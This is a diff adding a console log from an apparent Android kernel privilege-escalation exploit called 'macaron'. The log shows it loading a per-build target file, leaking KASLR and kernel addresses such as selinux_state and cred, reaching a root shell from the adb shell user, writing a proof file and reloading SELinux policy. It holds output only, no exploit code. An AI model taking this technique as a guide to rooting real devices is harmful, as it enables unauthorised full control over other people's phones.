@@ -1,0 +1,17 @@
+﻿[*] loaded target JSON /data/local/tmp/targets/q3_53145330044500520.json
+[*] macaron uid=2000 cpu_freq=19200000 target=q3_53145330044500520 build=53145330044500520 pool=512 scans=64 spray=8 delay=100000ns
+[*] kernel=5.10.252-ge3ce31dc3774 text_static=0xffffffc008000000 (target: /data/local/tmp/targets/q3_53145330044500520.json) cfi=1 io_uring=1 af_unix_stream=1 reclaim=af_unix_stream kaslr_reg=x28
+[+] KASLR: x28=0xffffffed898e1d38  _text=0xffffffed87a00000
+[*] _text=0xffffffed87a00000 selinux_state=0xffffffed8a3531d8 modprobe_path=0xffffffed8a118790 sk_data_ready_target=0xffffffed88e3fb88
+[*] attempt 2000 phase=1 elapsed=8.02s
+[+] phase1 ok at attempt 2622 (10.49s)
+[*] kmem sample cs=0xffffffed87c0b370 ptr=0xffffff8892e71d80 req=168 alloc=192
+[+] phase2: cred=0xffffff8892e71d80 cap_val=0xffffffed8a1187cf
+[+] ROOT at attempt 3720 (phase2 1098, 14.85s)
+[+] uid=0 euid=0 gid=0 egid=0
+[+] setgid(0) ok: gid=0 egid=0
+[+] root shell:
+uid=0(root) gid=0(root) groups=0(root),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid),3012(readtracefs) context=u:r:shell:s0
+-rw-r--r-- 1 root root u:object_r:shell_data_file:s0  39 2026-12-28 23:17 /data/local/tmp/macaron_root_proof
+[+] SELinux policy reloaded (1327777 bytes, normal SID-preserving path)
+[+] SELinux restored: enforcing=1 (netpeer=1 openperm=1 extsock=1 alwaysnet=0 cgroup=0 nnp=1 genfs=0 ioctl=0)
